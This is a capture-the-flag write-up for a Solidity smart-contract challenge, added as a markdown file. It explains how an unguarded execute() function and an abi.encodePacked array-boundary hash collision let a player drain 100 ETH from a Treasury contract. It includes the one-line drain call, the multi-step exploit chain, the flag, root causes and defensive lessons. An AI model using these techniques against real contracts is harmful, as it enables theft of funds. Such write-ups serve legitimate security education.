@@ -1,0 +1,200 @@
+---
+title: "Clash Bandit: An Unguarded execute() Beats the Intended Collision"
+description: "An ERC-7579-style Treasury contract exposes execute() with no sender check at all, draining 100 ETH in a single call — a strictly easier shortcut past an intended abi.encodePacked array-boundary collision."
+locale: en
+category: misc
+competition: bi0sCTF 2026
+difficulty: easy
+author: sakuya0x378
+publishedAt: 2026-12-10
+tags:
+  [
+    smart-contracts,
+    solidity,
+    access-control,
+    erc-7579,
+    abi-encodepacked,
+    array-boundary-collision,
+    foundry,
+  ]
+featured: false
+draft: false
+---
+
+## Introduction
+
+Clash Bandit hands out a small Foundry project: a `Treasury` contract that looks like it's implementing [ERC-7579](https://eips.ethereum.org/EIPS/eip-7579) (modular smart accounts — `execute`, `executeFromExecutor`, module install/uninstall, permission configs), plus an `ExecutionModule` that deposits and withdraws funds on behalf of users. `Setup.sol` funds the treasury with exactly 100 ETH and the win condition is:
+
+```solidity
+function isSolved() public view returns (bool) {
+    return player.balance > 100 ether; // strict inequality
+}
+```
+
+The contract *looks* like it's gating everything behind a permission system — executors, a whitelist, a pending-request mechanism — which is exactly the kind of surface that invites you to go find the clever bypass. The actual bug is much blunter than that.
+
+## Initial Analysis
+
+`Setup.sol`'s constructor tells you most of what you need up front:
+
+```solidity
+constructor(address _player) payable {
+    treasury = new Treasury();
+    executionModule = new ExecutionModule(address(treasury));
+    (bool success,) = address(treasury).call{value: INITIAL_FUNDING}("");
+    player = _player;
+
+    address[] memory executors = new address[](1);
+    address[] memory users = new address[](3);
+    uint256[] memory usersCountArray = new uint256[](2);
+    executors[0] = address(executionModule);
+    users[0] = player;
+    users[1] = address(this);
+    users[2] = msg.sender;
+    usersCountArray[0] = 3;
+    treasury.setPermissionConfig(executors, users, usersCountArray);
+    treasury.transferOwnership(msg.sender);
+}
+```
+
+Note what's *missing*: `setPermissionConfig` only **commits a hash** of the intended config (`executors`, `users`). `applyPermissionConfig` — the function that actually flips `installedModules[EXECUTOR][module] = true` and populates the `whitelisted` mapping — is **never called** in setup. So at the moment you connect, the module isn't installed as an executor yet, and nobody is whitelisted. That's clearly deliberate: it's bait for a config-manipulation bug.
+
+## Investigation
+
+Reading `Treasury.sol` top to bottom, three things jump out as "designed" vulnerabilities:
+
+**1. `applyPermissionConfig` has no access control (`Treasury.sol:154`):**
+
+```solidity
+function applyPermissionConfig(
+    address[] calldata executors,
+    address[] calldata users,
+    uint256[] calldata usersCountArray
+) external {
+    if (permissionConfigApplied) revert AlreadyApplied();
+    bytes32 h = keccak256(abi.encodePacked(executors, users));
+    if (h != permissionConfigHash) revert BadConfig();
+    ...
+}
+```
+
+Anyone can call this — you just need to reproduce the exact `(executors, users)` arrays that hash to the committed `permissionConfigHash`.
+
+**2. The hash doesn't commit the array boundary (`Treasury.sol:149` / `:161`):**
+
+```solidity
+bytes32 h = keccak256(abi.encodePacked(executors, users));
+```
+
+`abi.encodePacked` on two `address[]` arrays just concatenates their encoded elements with **no length prefix or separator** between them. `keccak256(abi.encodePacked(executors, users))` is therefore identical for any split of the same flattened address sequence. Setup committed `executors=[module]`, `users=[player, setup, deployer]` — but `executors=[module, player]`, `users=[setup, deployer]` hashes to **exactly the same value**, because the underlying byte sequence `[module, player, setup, deployer]` is unchanged; only where you declare the boundary between the two arrays differs.
+
+That means we can call `applyPermissionConfig` ourselves with a shifted split that installs **the player** as a `MODULE_TYPE_EXECUTOR`, alongside the real module.
+
+**3. `executeFromExecutor`'s return-value check is spoofable (`Treasury.sol:100-108`):**
+
+```solidity
+function executeFromExecutor(bytes32, bytes calldata executionCalldata) external payable {
+    ...
+    (bool ok, bytes memory returnData) = target.call{value: value}(data);
+    if (returnData.length >= 4) {
+        bytes4 onFundsReceivedSelector = 0x2eb63445;
+        bytes4 receivedSelector = abi.decode(returnData, (bytes4));
+        if (receivedSelector != onFundsReceivedSelector) revert SelectorMismatch();
+    } else {
+        revert InavlidReturnData();
+    }
+    ...
+}
+```
+
+Only the **first four bytes** of whatever the call target returns are checked. Any contract — including one the player deploys purely to receive funds — can just `return abi.encodePacked(bytes4(0x2eb63445))` and sail through, regardless of what it actually did with the money.
+
+Chained together, that's the "designed" path: become an executor via the hash collision, then call `executeFromExecutor` targeting a throwaway contract that accepts ETH and echoes the magic selector back.
+
+We also checked and ruled out a few other things while reading:
+
+- `withdrawFromRequest`'s `executeWhitelist`/`pendingTarget` dance toggles state that **nothing else reads** — `execute` and `executeFromExecutor` never consult `executeWhitelist`. It's a dead mechanism, not a path in.
+- `ExecutionModule.withdraw` requires `msg.sender == tx.origin`, which blocks the obvious reentrancy-via-contract angle even though balances are updated *after* the external call (`withdraw`, `ExecutionModule.sol:38-53`) — a real bug in isolation, just not reachable here.
+
+### The shortcut: `execute` has no access control at all
+
+While confirming the above, the simpler fact was staring back the whole time:
+
+```solidity
+function execute(bytes32, bytes calldata executionCalldata) external payable {
+    if (_locked) revert Reentrancy();
+    (address target, uint256 value, bytes memory data) =
+        abi.decode(executionCalldata, (address, uint256, bytes));
+    if (target == address(0)) revert ZeroAddress();
+    _locked = true;
+    (bool ok, ) = target.call{value: value}(data);
+    _locked = false;
+    require(ok, "exec failed");
+}
+```
+
+In a real ERC-7579 account, `execute` is the account's own entrypoint and must be gated to the account itself, its owner, or a trusted entrypoint/validator. Here it has **no `msg.sender` check whatsoever** — no owner check, no module lookup, nothing. Anyone can tell the treasury to call anything with any value, including draining its entire balance to themselves, with zero setup required.
+
+## Solution
+
+### The unintended shortcut (one transaction, no setup)
+
+```solidity
+treasury.execute(bytes32(0), abi.encode(player, 100 ether, bytes("")));
+```
+
+That's it. `target = player`, `value = 100 ether`, `data = ""`. The treasury's `.call{value: 100 ether}("")` sends the full balance straight to the player.
+
+**One subtlety:** `isSolved()` requires *strictly greater than* 100 ether, and the treasury holds exactly 100. If the player starts at 0 ETH, draining it lands exactly on 100 and the check fails. The player needs *some* starting balance first (the deploy script pre-funds the hardcoded player key), so the actual win is `player_starting_balance + 100 ether > 100 ether` — trivially true as long as the player isn't starting from a zero balance.
+
+### The intended path (verified, also works)
+
+For completeness — and because the flag's own name points at it — the designed three-step chain also succeeds:
+
+1. Call `applyPermissionConfig(executors', users', usersCountArray')` with the boundary shifted so the player is installed as `MODULE_TYPE_EXECUTOR` (same underlying address sequence, different split — reproduces `permissionConfigHash`).
+2. Deploy a tiny contract that accepts ETH and returns `abi.encodePacked(bytes4(0x2eb63445))` from a fallback/receive-adjacent call.
+3. Call `treasury.executeFromExecutor(bytes32(0), abi.encode(thatContract, 100 ether, ""))` as the now-installed player-executor.
+
+Both paths were implemented as Foundry tests and pass:
+
+```
+forge test -vv
+[PASS] testDrainViaUnguardedExecute
+[PASS] testPackedHashCollisionInstallsPlayerAsExecutor
+[PASS] testZeroStartIsExactly100AndNotSolved
+```
+
+### Against the live instance
+
+```
+nc <host> <port>
+```
+
+hands out `setup`, `player`, and `treasury` addresses plus RPC connection info. Signing and broadcasting the single `execute(...)` call above against the live chain drained the treasury (`0x0` balance afterward) and pushed the player to `100.9998...` ETH, at which point `Setup.isSolved()` returns `true`.
+
+```
+Flag: bi0sctf{3z_us3r_3sc4L473_3x3cu70r_c0ll1510nr33n7rY}
+```
+
+Decoded, the flag name reads "ez user escalate executor collision reentrancy" — confirming the author's intended path really was the permission-hash collision into `executeFromExecutor`. The missing access control on `execute` is a strictly easier, unintended shortcut to the same win condition, worth reporting alongside the intended solve.
+
+## Root Cause
+
+1. **`Treasury.execute` has no sender restriction.** In ERC-7579, `execute` is the account's own privileged entrypoint; this implementation forgot the single `if (msg.sender != owner)` (or equivalent entrypoint/validator check) that every other state-changing function in the same contract *does* have.
+2. **`applyPermissionConfig` is also missing an access check**, relying entirely on the committed hash as its only gate — which would be fine if the hash actually committed to an unambiguous input.
+3. **`abi.encodePacked` over two dynamic arrays does not commit the boundary between them.** Packed encoding concatenates elements with no length delimiter, so `keccak256(abi.encodePacked(a, b))` collides across any re-partition of the same flattened sequence. This is a well-known Solidity footgun (the same reason `abi.encodePacked` on multiple dynamic types is flagged by most static analyzers for signature/hash-collision risk).
+4. **The executor-return check only inspects 4 bytes of arbitrary call output**, so it authenticates nothing about what the call target actually did — only that it knows (or guesses) a public, hardcoded selector.
+
+## Lessons Learned
+
+- **Every privileged entrypoint needs an explicit sender check — no exceptions, especially not the "most powerful" function in the contract.** `execute` moved arbitrary value to an arbitrary target and was the one function that forgot to check who was calling it.
+- **Never `abi.encodePacked` two or more dynamic-length arrays/strings into a single hash you plan to treat as unambiguous.** Use `abi.encode` (which includes length-prefixing) or hash each array separately and combine the digests, so a re-partition of the same bytes can't reproduce the same commitment.
+- **A return-value check is not an authentication mechanism.** Checking 4 magic bytes from an arbitrary external call only filters out callees that didn't bother to mimic you — it does not establish that the intended operation actually happened.
+- **Dead code paths (the whitelist/`pendingTarget` dance here) are themselves a smell** — if a security mechanism exists but nothing enforces it, remove it or wire it in; a disconnected safety check reads as protection while providing none.
+
+## References
+
+- [ERC-7579: Minimal Modular Smart Accounts](https://eips.ethereum.org/EIPS/eip-7579)
+- [Solidity docs — `abi.encodePacked` and hash collisions](https://docs.soliditylang.org/en/latest/abi-spec.html#non-standard-packed-mode)
+- [SWC-133 — Hash Collisions With Multiple Variable Length Arguments](https://swcregistry.io/docs/SWC-133/)
+- [Foundry Book](https://book.getfoundry.sh/)
